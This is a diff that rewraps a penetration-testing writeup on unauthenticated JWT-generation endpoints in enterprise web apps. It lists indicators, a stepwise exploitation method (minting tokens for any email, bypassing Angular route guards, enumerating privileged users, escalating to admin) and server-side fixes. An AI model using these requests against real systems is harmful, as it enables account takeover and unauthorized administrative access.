@@ -2,22 +2,35 @@
 
 ## Overview
 
-Some enterprise applications expose JWT generation endpoint (often internal admin or impersonation feature) without authentication controls on API layer itself. Attacker who discovers this endpoint can obtain valid session token for any user by supplying only email address — no password or MFA is required. When combined with user directory endpoint that exposes role and organizational hierarchy information, attacker can enumerate privileged accounts and escalate to full administrative access.
+Some enterprise applications expose JWT generation endpoint (often internal
+admin or impersonation feature) without authentication controls on API layer
+itself. Attacker who discovers this endpoint can obtain valid session token for
+any user by supplying only email address — no password or MFA is required. When
+combined with user directory endpoint that exposes role and organizational
+hierarchy information, attacker can enumerate privileged accounts and escalate
+to full administrative access.
 
 ## Indicators of Vulnerability
 
-- JavaScript source bundles (Angular, React, Vue) contain references to functions like `createJWT`, `generateToken`, `actAs`, or `loginAs`
-- application has "impersonate user" or "act as" feature visible in admin UI — underlying API endpoint may lack authentication enforcement
-- user search or directory endpoint (`/api/findByEmail`, `/api/users/search`) returns role, group, and hierarchy information without requiring elevated privileges
-- Route guards are implemented only in client-side framework (Angular `CanActivate`, React router guards) with no server-side enforcement
-- JWT generation endpoint accepts simple JSON body with email field and returns token with no additional factors required
+- JavaScript source bundles (Angular, React, Vue) contain references to
+  functions like `createJWT`, `generateToken`, `actAs`, or `loginAs`
+- application has "impersonate user" or "act as" feature visible in admin UI —
+  underlying API endpoint may lack authentication enforcement
+- user search or directory endpoint (`/api/findByEmail`, `/api/users/search`)
+  returns role, group, and hierarchy information without requiring elevated
+  privileges
+- Route guards are implemented only in client-side framework (Angular
+  `CanActivate`, React router guards) with no server-side enforcement
+- JWT generation endpoint accepts simple JSON body with email field and returns
+  token with no additional factors required
 - Corporate email format is predictable (e.g., `firstname.lastname@company.com`)
 
 ## Exploitation Methodology
 
 ### Step 1: Analyze client-side JavaScript for API endpoints
 
-Download and deobfuscate application's JavaScript bundles. Search for authentication-related API calls:
+Download and deobfuscate application's JavaScript bundles. Search for
+authentication-related API calls:
 
 ```bash
 # Fetch and search application JS for token generation patterns:
@@ -43,7 +56,9 @@ Content-Type: application/json
 {"email": "test.user@company.com"}
 ```
 
-If endpoint returns JWT without requiring `Authorization` header or session cookie, it is unauthenticated. Decode response token to confirm it is valid, signed JWT for specified user:
+If endpoint returns JWT without requiring `Authorization` header or session
+cookie, it is unauthenticated. Decode response token to confirm it is valid,
+signed JWT for specified user:
 
 ```bash
 # Decode the returned token (no key needed — payload is base64url):
@@ -53,7 +68,8 @@ echo "<RETURNED_TOKEN>" | cut -d'.' -f2 | base64 -d 2>/dev/null | jq .
 
 ### Step 3: Set JWT as session credential
 
-Use token as cookie or Authorization header to authenticate subsequent API requests:
+Use token as cookie or Authorization header to authenticate subsequent API
+requests:
 
 ```http
 GET /api/v1/dashboard HTTP/1.1
@@ -65,7 +81,9 @@ Authorization: Bearer <GENERATED_TOKEN>
 
 ### Step 4: Bypass client-side route guards (if needed for UI exploration)
 
-Angular, React, and similar SPAs implement route guards in JavaScript. These can be patched in browser console for exploratory access, though all sensitive actions depend on API layer:
+Angular, React, and similar SPAs implement route guards in JavaScript. These can
+be patched in browser console for exploratory access, though all sensitive
+actions depend on API layer:
 
 ```javascript
 // Angular CanActivate/CanActivateChild bypass (browser console):
@@ -76,7 +94,8 @@ Angular, React, and similar SPAs implement route guards in JavaScript. These can
 
 ### Step 5: Enumerate privileged accounts via user directory
 
-Use session token obtained in Step 3 to query user directory and identify accounts with elevated roles:
+Use session token obtained in Step 3 to query user directory and identify
+accounts with elevated roles:
 
 ```http
 GET /api/findByEmail?email=firstname.lastname@company.com HTTP/1.1
@@ -165,28 +184,47 @@ HTTP/1.1 200 OK
 
 ## Validation and Impact Demonstration
 
-**CONFIRM:** Call JWT generation endpoint without any authentication headers or cookies. If valid JWT is returned, endpoint is unauthenticated. Decode token to confirm it contains email address supplied in request body.
+**CONFIRM:** Call JWT generation endpoint without any authentication headers or
+cookies. If valid JWT is returned, endpoint is unauthenticated. Decode token to
+confirm it contains email address supplied in request body.
 
 **EXPLOIT:**
 
 1. Generate JWT for known low-privilege account
 2. Use user directory to traverse management hierarchy
 3. Generate JWT for highest-privilege account found
-4. Use admin JWT to access all data, modify user accounts, and perform destructive operations
+4. Use admin JWT to access all data, modify user accounts, and perform
+   destructive operations
 
 **POC progression:**
 
-1. `POST /api/createJWT {"email":"employee@company.com"}` → JWT (no auth required)
-2. `GET /api/findByEmail?email=employee@company.com` with JWT → reveals manager chain
+1. `POST /api/createJWT {"email":"employee@company.com"}` → JWT (no auth
+   required)
+2. `GET /api/findByEmail?email=employee@company.com` with JWT → reveals manager
+   chain
 3. `POST /api/createJWT {"email":"sysadmin@company.com"}` → admin JWT
 4. `GET /api/v1/admin/users` with admin JWT → full user list returned
 5. `GET /api/v1/admin/projects` → all project data returned
-6. `PUT /api/v1/admin/users/12345/role {"role":"SystemAdmin"}` → privilege modification confirmed
+6. `PUT /api/v1/admin/users/12345/role {"role":"SystemAdmin"}` → privilege
+   modification confirmed
 
 ## Key Takeaways
 
-- Debug, impersonation, and "act as" features are legitimate for internal tooling but must be protected by server-side authentication and authorization checks — never by client-side guards alone. Client-side route guards are trivially bypassed in any browser.
-- pattern of exposing JWT generation without authentication is more common in enterprise systems built rapidly with internal tooling assumptions. Review all endpoints that generate or issue tokens, even those intended as admin-only features.
-- User directory endpoints that expose organizational hierarchy and role information create reliable escalation path when combined with JWT generation bypass. Combination of two is significantly more severe than either in isolation.
-- Predictable corporate email formats (<first.last@company.com>) reduce reconnaissance barrier to zero when combined with public employee directories such as LinkedIn.
-- Severity: **P1** (unauthenticated full system takeover) — attacker gains generate valid session tokens for any user, including administrators, with no credentials.
+- Debug, impersonation, and "act as" features are legitimate for internal
+  tooling but must be protected by server-side authentication and authorization
+  checks — never by client-side guards alone. Client-side route guards are
+  trivially bypassed in any browser.
+- pattern of exposing JWT generation without authentication is more common in
+  enterprise systems built rapidly with internal tooling assumptions. Review all
+  endpoints that generate or issue tokens, even those intended as admin-only
+  features.
+- User directory endpoints that expose organizational hierarchy and role
+  information create reliable escalation path when combined with JWT generation
+  bypass. Combination of two is significantly more severe than either in
+  isolation.
+- Predictable corporate email formats (<first.last@company.com>) reduce
+  reconnaissance barrier to zero when combined with public employee directories
+  such as LinkedIn.
+- Severity: **P1** (unauthenticated full system takeover) — attacker gains
+  generate valid session tokens for any user, including administrators, with no
+  credentials.
